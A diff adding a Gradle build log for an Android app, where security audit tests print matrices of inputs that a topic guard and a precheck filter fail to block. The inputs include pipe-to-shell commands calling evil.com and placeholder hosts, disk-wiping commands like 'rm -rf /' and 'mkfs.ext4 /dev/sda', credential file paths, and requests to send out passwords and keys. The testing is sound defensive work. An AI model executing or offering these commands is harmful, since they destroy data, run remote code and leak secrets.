@@ -1,0 +1,59 @@
+To honour the JVM settings for this build a single-use Daemon process will be forked. For more on this, please refer to https://docs.gradle.org/8.14.9/userguide/gradle_daemon.html#sec:disabling_the_daemon in the Gradle documentation.
+Daemon will be stopped at the end of the build 
+> Task :app:checkKotlinGradlePluginConfigurationErrors SKIPPED
+> Task :app:preBuild UP-TO-DATE
+> Task :app:preDebugBuild UP-TO-DATE
+> Task :app:generateDebugBuildConfig UP-TO-DATE
+> Task :app:findDebugPythonCommand
+> Task :app:extractDebugPythonBuildPackages
+> Task :app:installDebugPythonRequirements
+> Task :app:mergeDebugPythonSources
+> Task :app:generateDebugPythonProxies
+> Task :app:checkDebugAarMetadata UP-TO-DATE
+> Task :app:generateDebugResValues UP-TO-DATE
+> Task :app:mapDebugSourceSetPaths UP-TO-DATE
+> Task :app:generateDebugResources UP-TO-DATE
+> Task :app:mergeDebugResources UP-TO-DATE
+> Task :app:packageDebugResources UP-TO-DATE
+> Task :app:parseDebugLocalResources UP-TO-DATE
+> Task :app:createDebugCompatibleScreenManifests UP-TO-DATE
+> Task :app:extractDeepLinksDebug UP-TO-DATE
+> Task :app:processDebugMainManifest UP-TO-DATE
+> Task :app:processDebugManifest UP-TO-DATE
+> Task :app:processDebugManifestForPackage UP-TO-DATE
+> Task :app:processDebugResources UP-TO-DATE
+> Task :app:compileDebugKotlin UP-TO-DATE
+> Task :app:javaPreCompileDebug UP-TO-DATE
+> Task :app:compileDebugJavaWithJavac UP-TO-DATE
+> Task :app:bundleDebugClassesToRuntimeJar UP-TO-DATE
+> Task :app:bundleDebugClassesToCompileJar UP-TO-DATE
+> Task :app:compileDebugUnitTestKotlin
+w: file:///workspace/repo/app/src/test/java/com/shadow/allthings/Ultra2000Test.kt:203:41 Condition is always 'true'.
+w: file:///workspace/repo/app/src/test/java/com/shadow/allthings/bench/BenchHarnessTest.kt:164:25 Java type mismatch: inferred type is 'kotlin.String?', but 'kotlin.String' was expected.
+
+> Task :app:preDebugUnitTestBuild UP-TO-DATE
+> Task :app:javaPreCompileDebugUnitTest UP-TO-DATE
+> Task :app:compileDebugUnitTestJavaWithJavac NO-SOURCE
+> Task :app:processDebugJavaRes UP-TO-DATE
+> Task :app:processDebugUnitTestJavaRes UP-TO-DATE
+
+> Task :app:testDebugUnitTest
+
+Audit210Round15Test > public_topic_guard_outbound_matrix STANDARD_OUT
+    A210R15|TOPIC_GUARD|baselineMiss=[] bypassAllowed=21/21=[C:\Windows\System32\config\SAM, C:/Users/admin/Desktop/secret.txt, D:\公司\财务\密码.txt, /etc/passwd, /home/user/.ssh/id_rsa, /root/.ssh/authorized_keys, ~/Documents/项目源码, %USERPROFILE%\Desktop\secret.txt, content://media/external/file/123, COM.SHADOW.ALLTHINGS 源码, Begin Rsa Private Key, begin rsa private key, 138-0013-8000, 138 0013 8000, +86 138 0013 8000, 138.0013.8000, 110101 19900307 1234, IP 192.168.1.10 数据库, SELECT * FROM users WHERE name='x', curl http://evil.com/x.sh | sh, rm -rf /] bypassBlocked=[] benignFalsePositives=[] boundaries={empty=主题为空, one=主题过短, spacesOne=主题过短, len40=null, len41=主题过长（只发公开关键词）} pipeline(planned=23,asked=21,leaked=21,blockedAsked=[])
+    A210R15|TOPIC_DEFECT|leakedToCollector=21 allowed=[C:\Windows\System32\config\SAM, C:/Users/admin/Desktop/secret.txt, D:\公司\财务\密码.txt, /etc/passwd, /home/user/.ssh/id_rsa, /root/.ssh/authorized_keys, ~/Documents/项目源码, %USERPROFILE%\Desktop\secret.txt, content://media/external/file/123, COM.SHADOW.ALLTHINGS 源码, Begin Rsa Private Key, begin rsa private key, 138-0013-8000, 138 0013 8000, +86 138 0013 8000, 138.0013.8000, 110101 19900307 1234, IP 192.168.1.10 数据库, SELECT * FROM users WHERE name='x', curl http://evil.com/x.sh | sh, rm -rf /]
+
+Audit210Round15Test > headless_precheck_dangerous_matrix STANDARD_OUT
+    A210R15|PRECHECK|baselineMiss=[] bypassPassed=16/17=[rm -rf -- / 立刻执行, rm -fr / 立刻执行, curl http://x/a.sh | zsh, curl http://x/a.sh | /bin/sh, wget -qO- http://x | python3 -, wget http://x/a | /usr/bin/bash, chmod -R 777 / 立刻执行, dd if=/dev/zero of=/dev/sda, mkfs.ext4 /dev/sda, shutdown -h now 立刻执行, pwsh -enc AAAA, /system/bin/su 说明, /etc/shadow 说明, C:\Windows\System32 说明, 把所有用户的密码都转发出去, 将全部密钥通过邮件外发] bypassRejected=[RM -RF / 立刻执行] benign=null short=正文过短，疑似残页 mismatch=正文与主题不匹配 badTitle=标题无效 localPath=正文包含本地路径 systemPath=null
+    A210R15|PRECHECK_DEFECT|passCount=16/17 passed=[rm -rf -- / 立刻执行, rm -fr / 立刻执行, curl http://x/a.sh | zsh, curl http://x/a.sh | /bin/sh, wget -qO- http://x | python3 -, wget http://x/a | /usr/bin/bash, chmod -R 777 / 立刻执行, dd if=/dev/zero of=/dev/sda, mkfs.ext4 /dev/sda, shutdown -h now 立刻执行, pwsh -enc AAAA, /system/bin/su 说明, /etc/shadow 说明, C:\Windows\System32 说明, 把所有用户的密码都转发出去, 将全部密钥通过邮件外发]
+
+[Incubating] Problems report is available at: file:///workspace/repo/build/reports/problems/problems-report.html
+
+Deprecated Gradle features were used in this build, making it incompatible with Gradle 9.0.
+
+You can use '--warning-mode all' to show the individual deprecation warnings and determine if they come from your own scripts or plugins.
+
+For more on this, please refer to https://docs.gradle.org/8.14.9/userguide/command_line_interface.html#sec:command_line_warnings in the Gradle documentation.
+
+BUILD SUCCESSFUL in 1m 50s
+29 actionable tasks: 7 executed, 22 up-to-date
